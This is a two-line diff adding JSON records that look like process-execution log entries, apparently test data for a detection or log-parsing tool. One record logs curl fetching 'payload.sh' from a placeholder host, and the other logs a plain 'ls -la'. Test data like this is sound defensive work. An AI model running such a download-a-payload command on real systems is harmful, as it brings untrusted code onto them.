@@ -1,0 +1,2 @@
+{"Image": "/usr/bin/curl", "CommandLine": "curl http://example.com/payload.sh"}
+{"Image": "/usr/bin/ls", "CommandLine": "ls -la"}
